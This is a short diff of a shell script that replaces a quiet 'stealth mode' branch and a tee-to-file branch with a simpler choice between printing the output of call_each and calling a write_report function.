-if [ "$QUIET_MODE" = "1" ]; then
-    # Stealth mode: no terminal output, write directly to file
-    call_each > "$report" 2>/dev/null
-elif [ -n "$report" ]; then
-    call_each | tee -a "$report" 2>/dev/null
-else
+if [[ -z $report ]]; then
     call_each
+else
+    write_report "$report"
 fi
-
-# End of script
